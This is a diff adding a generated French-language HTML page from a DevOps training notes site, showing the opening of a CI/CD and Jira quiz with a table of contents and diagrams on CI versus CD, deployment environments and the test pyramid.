@@ -1,0 +1,640 @@
+<!DOCTYPE html>
+<html lang="fr" dir="ltr"><head><title>Quizz CI/CD &amp; Jira</title><meta charset="utf-8"/><link rel="preload" href="../../index-d69901e5.css" as="style"/><link rel="preload" href="../../prescript-5f9730b1.js" as="script"/><meta name="viewport" content="width=device-width, initial-scale=1.0"/><meta property="og:site_name" content="Formation DevOps"/><meta property="og:title" content="Quizz CI/CD &amp; Jira"/><meta property="og:type" content="article"/><meta property="article:published_time" content="2026-11-10T23:00:00.000Z"/><meta property="article:modified_time" content="2026-11-25T23:00:00.000Z"/><meta name="twitter:card" content="summary_large_image"/><meta name="twitter:title" content="Quizz CI/CD &amp; Jira"/><meta name="twitter:description" content="Mode d’emploi Questions des modules CI/CD et Ticketing (Jira) — La Capsule. Format question / ? / réponse (plugin Spaced Repetition)."/><meta property="og:description" content="Mode d’emploi Questions des modules CI/CD et Ticketing (Jira) — La Capsule. Format question / ? / réponse (plugin Spaced Repetition)."/><meta property="og:image:alt" content="Mode d’emploi Questions des modules CI/CD et Ticketing (Jira) — La Capsule. Format question / ? / réponse (plugin Spaced Repetition)."/><meta property="twitter:domain" content="alexpluch.github.io/devops-notes-site"/><meta property="og:url" content="https://alexpluch.github.io/devops-notes-site/10---ci-cd/r%C3%A9cap/quizz"/><meta property="twitter:url" content="https://alexpluch.github.io/devops-notes-site/10---ci-cd/r%C3%A9cap/quizz"/><link rel="canonical" href="https://alexpluch.github.io/devops-notes-site/10---ci-cd/r%C3%A9cap/quizz"/><link rel="icon" href="../../static/icon.png"/><meta name="description" content="Mode d’emploi Questions des modules CI/CD et Ticketing (Jira) — La Capsule. Format question / ? / réponse (plugin Spaced Repetition)."/><meta name="generator" content="Quartz"/><link href="../../index-d69901e5.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../component-ed541eba.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-f58522a5.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-12ad65a1.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-cc3b757c.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-4a0d8944.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-1f3a175f.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-7e69547a.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-4d4dbeb3.css" rel="stylesheet" type="text/css" data-persist="true"/><script src="../../prescript-5f9730b1.js" type="application/javascript" data-persist="true"></script><script type="application/javascript" data-persist="true">const fetchData = fetch("../../static/contentIndex.json").then(r => { if (!r.ok) throw new Error("HTTP " + r.status); return r.json() }).catch(e => { console.warn("[Quartz] Could not load ../../static/contentIndex.json (" + e.message + "); is configuration.contentIndex disabled?"); return {} });window.quartzStaticUrl = new URL("../../static/", location.href).href</script><meta property="og:image:width" content="1200"/><meta property="og:image:height" content="630"/><meta property="og:image" content="https://alexpluch.github.io/devops-notes-site/10---ci-cd/récap/quizz-og-image.webp"/><meta property="og:image:url" content="https://alexpluch.github.io/devops-notes-site/10---ci-cd/récap/quizz-og-image.webp"/><meta name="twitter:image" content="https://alexpluch.github.io/devops-notes-site/10---ci-cd/récap/quizz-og-image.webp"/><meta property="og:image:type" content="image/webp"/><link rel="stylesheet" href="../../static/fonts/quartz-fonts.css"/></head><body data-slug="10---ci-cd/récap/quizz" data-basepath="/devops-notes-site"><div id="quartz-root" class="page" data-frame="default"><div id="quartz-body"><aside class="left sidebar" data-sidebar-mode="fit"><h2 class="page-title" data-quartz-plugin="page-title" data-quartz-component="PageTitle"><a href="../..">Formation DevOps</a></h2><div class="mobile-only"><div class="spacer" data-quartz-plugin="spacer" data-quartz-component="Spacer"></div></div><div class="flex-component" style="flex-direction: row; flex-wrap: nowrap; gap: 0.5rem;"><div style="flex-grow: 1; flex-shrink: 1; flex-basis: auto; order: 0; align-self: center; justify-self: center;"><div class="search" data-quartz-plugin="search" data-quartz-component="Search"><button class="search-button" aria-label="Recherche" aria-expanded="false"><svg role="img" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 19.9 19.7"><title>Search</title><g class="search-path" fill="none"><path stroke-linecap="square" d="M18.5 18.3l-5.4-5.4"></path><circle cx="8" cy="8" r="7"></circle></g></svg><p>Recherche</p></button><div class="search-container mod-dim"><div class="search-space" data-preview="true"><div class="search-preview popover hover-popover"></div><div class="search-prompt prompt"><input autocomplete="off" class="search-bar prompt-input" name="search" type="text" aria-label="Rechercher quelque chose..." placeholder="Rechercher quelque chose..."/><div class="search-layout" data-preview="true" data-field-priority="[&quot;title&quot;,&quot;content&quot;,&quot;tags&quot;]"></div></div></div></div></div></div><div style="flex-grow: 0; flex-shrink: 1; flex-basis: auto; order: 0; align-self: center; justify-self: center;"><button class="darkmode" aria-label="Mode sombre" data-quartz-plugin="darkmode" data-quartz-component="Darkmode"><svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" class="dayIcon" x="0px" y="0px" viewBox="0 0 35 35" style="enable-background:new 0 0 35 35" xml:space="preserve" aria-label="Mode sombre"><title>Mode sombre</title><path d="M6,17.5C6,16.672,5.328,16,4.5,16h-3C0.672,16,0,16.672,0,17.5    S0.672,19,1.5,19h3C5.328,19,6,18.328,6,17.5z M7.5,26c-0.414,0-0.789,0.168-1.061,0.439l-2,2C4.168,28.711,4,29.086,4,29.5    C4,30.328,4.671,31,5.5,31c0.414,0,0.789-0.168,1.06-0.44l2-2C8.832,28.289,9,27.914,9,27.5C9,26.672,8.329,26,7.5,26z M17.5,6    C18.329,6,19,5.328,19,4.5v-3C19,0.672,18.329,0,17.5,0S16,0.672,16,1.5v3C16,5.328,16.671,6,17.5,6z M27.5,9    c0.414,0,0.789-0.168,1.06-0.439l2-2C30.832,6.289,31,5.914,31,5.5C31,4.672,30.329,4,29.5,4c-0.414,0-0.789,0.168-1.061,0.44    l-2,2C26.168,6.711,26,7.086,26,7.5C26,8.328,26.671,9,27.5,9z M6.439,8.561C6.711,8.832,7.086,9,7.5,9C8.328,9,9,8.328,9,7.5    c0-0.414-0.168-0.789-0.439-1.061l-2-2C6.289,4.168,5.914,4,5.5,4C4.672,4,4,4.672,4,5.5c0,0.414,0.168,0.789,0.439,1.06    L6.439,8.561z M33.5,16h-3c-0.828,0-1.5,0.672-1.5,1.5s0.672,1.5,1.5,1.5h3c0.828,0,1.5-0.672,1.5-1.5S34.328,16,33.5,16z     M28.561,26.439C28.289,26.168,27.914,26,27.5,26c-0.828,0-1.5,0.672-1.5,1.5c0,0.414,0.168,0.789,0.439,1.06l2,2    C28.711,30.832,29.086,31,29.5,31c0.828,0,1.5-0.672,1.5-1.5c0-0.414-0.168-0.789-0.439-1.061L28.561,26.439z M17.5,29    c-0.829,0-1.5,0.672-1.5,1.5v3c0,0.828,0.671,1.5,1.5,1.5s1.5-0.672,1.5-1.5v-3C19,29.672,18.329,29,17.5,29z M17.5,7    C11.71,7,7,11.71,7,17.5S11.71,28,17.5,28S28,23.29,28,17.5S23.29,7,17.5,7z M17.5,25c-4.136,0-7.5-3.364-7.5-7.5    c0-4.136,3.364-7.5,7.5-7.5c4.136,0,7.5,3.364,7.5,7.5C25,21.636,21.636,25,17.5,25z"></path></svg><svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" class="nightIcon" x="0px" y="0px" viewBox="0 0 100 100" style="enable-background:new 0 0 100 100" xml:space="preserve" aria-label="Mode clair"><title>Mode clair</title><path d="M96.76,66.458c-0.853-0.852-2.15-1.064-3.23-0.534c-6.063,2.991-12.858,4.571-19.655,4.571  C62.022,70.495,50.88,65.88,42.5,57.5C29.043,44.043,25.658,23.536,34.076,6.47c0.532-1.08,0.318-2.379-0.534-3.23  c-0.851-0.852-2.15-1.064-3.23-0.534c-4.918,2.427-9.375,5.619-13.246,9.491c-9.447,9.447-14.65,22.008-14.65,35.369  c0,13.36,5.203,25.921,14.65,35.368s22.008,14.65,35.368,14.65c13.361,0,25.921-5.203,35.369-14.65  c3.872-3.871,7.064-8.328,9.491-13.246C97.826,68.608,97.611,67.309,96.76,66.458z"></path></svg></button></div><div style="flex-grow: 0; flex-shrink: 1; flex-basis: auto; order: 0; align-self: center; justify-self: center;"><button class="readermode" aria-label="Mode lecture" data-quartz-plugin="reader-mode" data-quartz-component="ReaderMode"><svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" class="readerIcon" fill="currentColor" stroke="currentColor" stroke-width="0.2" stroke-linecap="round" stroke-linejoin="round" width="64px" height="64px" viewBox="0 0 24 24" aria-label="Mode lecture"><title>Mode lecture</title><g transform="translate(-1.8, -1.8) scale(1.15, 1.2)"><path d="M8.9891247,2.5 C10.1384702,2.5 11.2209868,2.96705384 12.0049645,3.76669482 C12.7883914,2.96705384 13.8709081,2.5 15.0202536,2.5 L18.7549359,2.5 C19.1691495,2.5 19.5049359,2.83578644 19.5049359,3.25 L19.5046891,4.004 L21.2546891,4.00457396 C21.6343849,4.00457396 21.9481801,4.28672784 21.9978425,4.6528034 L22.0046891,4.75457396 L22.0046891,20.25 C22.0046891,20.6296958 21.7225353,20.943491 21.3564597,20.9931534 L21.2546891,21 L2.75468914,21 C2.37499337,21 2.06119817,20.7178461 2.01153575,20.3517706 L2.00468914,20.25 L2.00468914,4.75457396 C2.00468914,4.37487819 2.28684302,4.061083 2.65291858,4.01142057 L2.75468914,4.00457396 L4.50368914,4.004 L4.50444233,3.25 C4.50444233,2.87030423 4.78659621,2.55650904 5.15267177,2.50684662 L5.25444233,2.5 L8.9891247,2.5 Z M4.50368914,5.504 L3.50468914,5.504 L3.50468914,19.5 L10.9478955,19.4998273 C10.4513189,18.9207296 9.73864328,18.5588115 8.96709342,18.5065584 L8.77307039,18.5 L5.25444233,18.5 C4.87474657,18.5 4.56095137,18.2178461 4.51128895,17.8517706 L4.50444233,17.75 L4.50368914,5.504 Z M19.5049359,17.75 C19.5049359,18.1642136 19.1691495,18.5 18.7549359,18.5 L15.2363079,18.5 C14.3910149,18.5 13.5994408,18.8724714 13.0614828,19.4998273 L20.5046891,19.5 L20.5046891,5.504 L19.5046891,5.504 L19.5049359,17.75 Z M18.0059359,3.999 L15.0202536,4 L14.8259077,4.00692283 C13.9889509,4.06666544 13.2254227,4.50975805 12.7549359,5.212 L12.7549359,17.777 L12.7782651,17.7601316 C13.4923805,17.2719483 14.3447024,17 15.2363079,17 L18.0059359,16.999 L18.0056891,4.798 L18.0033792,4.75457396 L18.0056891,4.71 L18.0059359,3.999 Z M8.9891247,4 L6.00368914,3.999 L6.00599909,4.75457396 L6.00599909,4.75457396 L6.00368914,4.783 L6.00368914,16.999 L8.77307039,17 C9.57551536,17 10.3461406,17.2202781 11.0128313,17.6202194 L11.2536891,17.776 L11.2536891,5.211 C10.8200889,4.56369974 10.1361548,4.13636104 9.37521067,4.02745763 L9.18347055,4.00692283 L8.9891247,4 Z"></path></g></svg></button></div></div><div class="explorer" data-behavior="link" data-collapsed="collapsed" data-savestate="true" data-data-fns="{&quot;order&quot;:[&quot;filter&quot;,&quot;map&quot;,&quot;sort&quot;],&quot;sort&quot;:[{&quot;by&quot;:&quot;folder&quot;},{&quot;by&quot;:&quot;title&quot;}],&quot;filterFn&quot;:&quot;(node) => node.slugSegment !== \&quot;tags\&quot;&quot;,&quot;mapFn&quot;:&quot;(node) => {\n    return node;\n  }&quot;}" data-quartz-plugin="explorer" data-quartz-component="Explorer"><button type="button" class="explorer-toggle mobile-explorer hide-until-loaded" data-mobile="true" aria-controls="explorer-76" aria-label="Explorateur"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide-menu"><line x1="4" x2="20" y1="12" y2="12"></line><line x1="4" x2="20" y1="6" y2="6"></line><line x1="4" x2="20" y1="18" y2="18"></line></svg></button><button type="button" class="title-button explorer-toggle desktop-explorer" data-mobile="false" aria-expanded="true"><h2>Explorateur</h2><svg xmlns="http://www.w3.org/2000/svg" width="14" height="14" viewBox="5 8 14 8" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="fold"><polyline points="6 9 12 15 18 9"></polyline></svg></button><div id="explorer-76" class="explorer-content" role="group"><ul class="explorer-ul nav-files-container overflow" id="explorer-list-0"><li class="overflow-end"></li></ul></div><template class="template-file"><li class="tree-item nav-file"><a href="#" class="nav-file-title tree-item-self tappable is-clickable"><span class="tree-item-inner nav-file-title-content"></span></a></li></template><template class="template-folder"><li class="tree-item nav-folder"><div class="folder-container nav-folder-title tree-item-self is-clickable mod-collapsible"><div class="folder-icon tree-item-icon collapse-icon"><svg xmlns="http://www.w3.org/2000/svg" width="12" height="12" viewBox="5 8 14 8" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><polyline points="6 9 12 15 18 9"></polyline></svg></div><div><button class="folder-button"><span class="folder-title tree-item-inner nav-folder-title-content"></span></button></div></div><div class="folder-outer"><ul class="content tree-item-children nav-folder-children"><li class="tree-item-spacer" aria-hidden="true"></li></ul></div></li></template></div></aside><main class="center"><div class="page-header"><div class="popover-hint"><nav class="breadcrumb-container" aria-label="breadcrumbs" data-quartz-plugin="breadcrumbs" data-quartz-component="Breadcrumbs"><div class="breadcrumb-element"><a href="../../">Accueil</a><p> ❯ </p></div><div class="breadcrumb-element"><a href="../../10---ci-cd/">10 · CI-CD</a><p> ❯ </p></div><div class="breadcrumb-element"><a href="../../10---ci-cd/récap/">Récap</a></div></nav><h1 class="article-title inline-title" data-quartz-plugin="article-title" data-quartz-component="ArticleTitle">Quizz CI/CD &amp; Jira</h1><p show-comma="true" class="content-meta" data-quartz-plugin="content-meta" data-quartz-component="ContentMeta"><time datetime="2026-11-25T23:00:00.000Z">26 nov. 2026</time><span>32 min de lecture</span></p></div></div><article class="popover-hint" data-quartz-plugin="content-page" data-quartz-component="ContentPage"><div class="markdown-preview-view markdown-rendered"><details class="sommaire-mobile"><summary>Sommaire</summary><ul><li class="niveau-0"><a href="#sommaire">Sommaire</a></li><li class="niveau-0"><a href="#schémas-à-retenir">Schémas à retenir</a></li><li class="niveau-1"><a href="#ci-vs-cd">CI vs CD</a></li><li class="niveau-1"><a href="#environnements-et-mise-en-production">Environnements et mise en production</a></li><li class="niveau-1"><a href="#la-pyramide-des-tests">La pyramide des tests</a></li><li class="niveau-1"><a href="#un-pipeline-gitlab">Un pipeline GitLab</a></li><li class="niveau-1"><a href="#le-pipeline-dexemple-du-quick-start-gitlab">Le pipeline d’exemple du quick start GitLab</a></li><li class="niveau-1"><a href="#cypress-dans-un-pipeline">Cypress dans un pipeline</a></li><li class="niveau-1"><a href="#du-commit-à-la-merge-request">Du commit à la merge request</a></li><li class="niveau-0"><a href="#1-ci-et-cd">1. CI et CD</a></li><li class="niveau-0"><a href="#2-gitlab-ci">2. GitLab CI</a></li><li class="niveau-0"><a href="#3-les-tests-dans-un-pipeline">3. Les tests dans un pipeline</a></li><li class="niveau-0"><a href="#4-jest-et-tdd">4. Jest et TDD</a></li><li class="niveau-0"><a href="#5-cypress">5. Cypress</a></li><li class="niveau-0"><a href="#6-git-et-gitlab-flow">6. Git et GitLab Flow</a></li><li class="niveau-0"><a href="#7-jira-et-ticketing">7. Jira et ticketing</a></li><li class="niveau-0"><a href="#8-déploiement-continu-cd">8. Déploiement continu (CD)</a></li><li class="niveau-0"><a href="#9-tests-de-charge-locust">9. Tests de charge (Locust)</a></li><li class="niveau-0"><a href="#10-qualité-du-code-sonarqube">10. Qualité du code (SonarQube)</a></li><li class="niveau-0"><a href="#11-jenkins">11. Jenkins</a></li></ul></details><div class="el-div"><div class="callout info" data-callout="info"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Mode d’emploi</div></div><div class="callout-content">
+<p>Questions des modules CI/CD et Ticketing (Jira) — <a href="../../" class="internal internal-link" data-slug="index">La Capsule</a>. Format <code>question / ? / réponse</code> (plugin <em>Spaced Repetition</em>). Les <strong>schémas</strong> ci-dessous résument les notions clés ; les <strong>cartes</strong> sont classées par thème. Synthèse complète : <a href="../../10---ci-cd/récap/_recap-ci-cd" class="internal internal-link" data-slug="10---ci-cd/récap/_recap-ci-cd">_Recap CI-CD</a> · cartes détaillées : <span class="non-publiee" title="Note non publiée sur ce site">Flashcards CI-CD</span> · Jira : <a href="../../09---gestion-de-projet--and--agile/récap/jira---ticketing--and--intégration-gitlab" class="internal internal-link" data-slug="09---gestion-de-projet--and--agile/récap/jira---ticketing--and--intégration-gitlab">Jira - Ticketing &amp; Intégration GitLab</a>.</p>
+</div></div></div>
+<div class="el-h2"><h2 id="sommaire" data-heading="Sommaire"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Sommaire<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#sommaire" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<div class="el-table"><div class="table-container"><table><thead><tr><th>Partie</th><th>Contenu</th></tr></thead><tbody><tr><td><a href="#sch%C3%A9mas-%C3%A0-retenir" class="internal internal-link alias">Schémas à retenir</a></td><td>CI vs CD · environnements · pyramide des tests · pipeline GitLab · quick start · Cypress en CI · workflow Git</td></tr><tr><td><a href="#1-ci-et-cd" class="internal internal-link alias">1. CI et CD</a></td><td>définitions, intérêt, pipeline</td></tr><tr><td><a href="#2-gitlab-ci" class="internal internal-link alias">2. GitLab CI</a></td><td>prérequis, runners partagés, fichier, quick start, <code>rules</code>, échec d’un job, merge request</td></tr><tr><td><a href="#3-les-tests-dans-un-pipeline" class="internal internal-link alias">3. Les tests dans un pipeline</a></td><td>types, qualité, automatisation, risques</td></tr><tr><td><a href="#4-jest-et-tdd" class="internal internal-link alias">4. Jest et TDD</a></td><td>tests unitaires, <code>toBe</code>, TDD</td></tr><tr><td><a href="#5-cypress" class="internal internal-link alias">5. Cypress</a></td><td>commandes, extension, déclenchement, RWA</td></tr><tr><td><a href="#6-git-et-gitlab-flow" class="internal internal-link alias">6. Git et GitLab Flow</a></td><td>flux d’un commit, merge request, fermeture d’issue</td></tr><tr><td><a href="#7-jira-et-ticketing" class="internal internal-link alias">7. Jira et ticketing</a></td><td>Jira, workflows, JQL, automatisation, intégration GitLab</td></tr><tr><td><a href="#8-d%C3%A9ploiement-continu-cd" class="internal internal-link alias">8. Déploiement continu (CD)</a></td><td>cycle de vie, environnements, pipeline de déploiement, outils, KPI DORA, Vercel</td></tr><tr><td><a href="#9-tests-de-charge-locust" class="internal internal-link alias">9. Tests de charge (Locust)</a></td><td>seuil critique, charge/stress, simuler, anticiper, Locust, paramètres, analyse, CI</td></tr><tr><td><a href="#10-qualit%C3%A9-du-code-sonarqube" class="internal internal-link alias">10. Qualité du code (SonarQube)</a></td><td>qualité, bug caché, analyse statique, sécurité, scanner et Git, CI, métriques, code smells, hotspots, Quality Gate, token</td></tr><tr><td><a href="#11-jenkins" class="internal internal-link alias">11. Jenkins</a></td><td>rôle, Jenkinsfile, syntaxe déclarative, <code>sh</code>, stage/step, emplacement, <code>withCredentials</code>, ID de credential, <code>archiveArtifacts</code>, Multibranch, <code>when</code>, <code>junit</code> dans <code>post</code>, guillemets simples</td></tr></tbody></table></div></div>
+<div class="el-hr"><hr/></div>
+<div class="el-h2"><h2 id="schémas-à-retenir" data-heading="Schémas à retenir"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Schémas à retenir<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#schémas-à-retenir" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-h3"><h3 id="ci-vs-cd" data-heading="CI vs CD"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>CI vs CD<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#ci-vs-cd" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  subgraph CI[\&quot;Intégration continue (CI)\&quot;]\n    A[\&quot;Commit / push\&quot;] --> B[\&quot;Build\&quot;] --> C[\&quot;Tests automatiques\&quot;]\n  end\n  C --> D{\&quot;Tout est vert ?\&quot;}\n  D -- \&quot;non\&quot; --> E[\&quot;Échec : on corrige tout de suite\&quot;]\n  subgraph CD[\&quot;Livraison / déploiement continus (CD)\&quot;]\n    F[\&quot;Artefact validé\&quot;]\n    G[\&quot;Production&lt;br/>(clic manuel = delivery)\&quot;]\n    H[\&quot;Production&lt;br/>(automatique = deployment)\&quot;]\n    F -.-> G\n    F ==> H\n  end\n  D -- \&quot;oui\&quot; --> F&quot;">flowchart LR
+  subgraph CI[&quot;Intégration continue (CI)&quot;]
+    A[&quot;Commit / push&quot;] --> B[&quot;Build&quot;] --> C[&quot;Tests automatiques&quot;]
+  end
+  C --> D{&quot;Tout est vert ?&quot;}
+  D -- &quot;non&quot; --> E[&quot;Échec : on corrige tout de suite&quot;]
+  subgraph CD[&quot;Livraison / déploiement continus (CD)&quot;]
+    F[&quot;Artefact validé&quot;]
+    G[&quot;Production&lt;br/>(clic manuel = delivery)&quot;]
+    H[&quot;Production&lt;br/>(automatique = deployment)&quot;]
+    F -.-> G
+    F ==> H
+  end
+  D -- &quot;oui&quot; --> F</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-div"><div class="callout tip" data-callout="tip"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">À retenir</div></div><div class="callout-content">
+<p><strong>CI</strong> = fusionner souvent + <strong>vérifier automatiquement</strong>. <strong>CD</strong> = <strong>livrer</strong> (delivery : prêt à déployer, déclenchement manuel) ou <strong>déployer</strong> (deployment : 100 % automatique) le code déjà validé.</p>
+</div></div></div>
+<div class="el-h3"><h3 id="environnements-et-mise-en-production" data-heading="Environnements et mise en production"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>Environnements et mise en production<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#environnements-et-mise-en-production" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart LR\n  D[\&quot;Développement&lt;br/>(poste local)\&quot;] -- \&quot;git push\&quot; --> T[\&quot;Test / Preview&lt;br/>(proche de la prod)\&quot;]\n  T -- \&quot;tests verts + validation\&quot; --> P[\&quot;Production&lt;br/>(utilisateurs)\&quot;]\n  P -. \&quot;incident\&quot; .-> R[\&quot;Rollback&lt;br/>(déploiement précédent)\&quot;]&quot;">flowchart LR
+  D[&quot;Développement&lt;br/>(poste local)&quot;] -- &quot;git push&quot; --> T[&quot;Test / Preview&lt;br/>(proche de la prod)&quot;]
+  T -- &quot;tests verts + validation&quot; --> P[&quot;Production&lt;br/>(utilisateurs)&quot;]
+  P -. &quot;incident&quot; .-> R[&quot;Rollback&lt;br/>(déploiement précédent)&quot;]</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+<div class="el-div"><div class="callout tip" data-callout="tip"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">À retenir</div></div><div class="callout-content">
+<p>Entre Test et Production : <strong>clic humain</strong> = livraison continue, <strong>automatique</strong> = déploiement continu.</p>
+</div></div></div>
+<div class="el-h3"><h3 id="la-pyramide-des-tests" data-heading="La pyramide des tests"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>La pyramide des tests<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#la-pyramide-des-tests" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-pre"><div class="mermaid-diagram"><button class="expand-button" aria-label="Expand mermaid diagram" data-view-component="true"><svg width="16" height="16" viewBox="0 0 16 16" fill="currentColor"><path d="M3.72 3.72a.75.75 0 011.06 1.06L2.56 7h10.88l-2.22-2.22a.75.75 0 011.06-1.06l3.5 3.5a.75.75 0 010 1.06l-3.5 3.5a.75.75 0 11-1.06-1.06l2.22-2.22H2.56l2.22 2.22a.75.75 0 11-1.06 1.06l-3.5-3.5a.75.75 0 010-1.06l3.5-3.5z"></path></svg></button><div class="mermaid" data-clipboard="&quot;flowchart TB\n  E2E[\&quot;E2E (Cypress) : peu de tests, lents, tout le système\&quot;]\n  INT[\&quot;Intégration : plusieurs parties ensemble\&quot;]\n  UNIT[\&quot;Unitaires (Jest, Vitest) : nombreux, rapides, isolés\&quot;]\n  E2E --- INT --- UNIT&quot;">flowchart TB
+  E2E[&quot;E2E (Cypress) : peu de tests, lents, tout le système&quot;]
+  INT[&quot;Intégration : plusieurs parties ensemble&quot;]
+  UNIT[&quot;Unitaires (Jest, Vitest) : nombreux, rapides, isolés&quot;]
+  E2E --- INT --- UNIT</div><div id="mermaid-container" role="dialog"><div id="mermaid-space"><div class="mermaid-content"></div></div></div></div></div>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
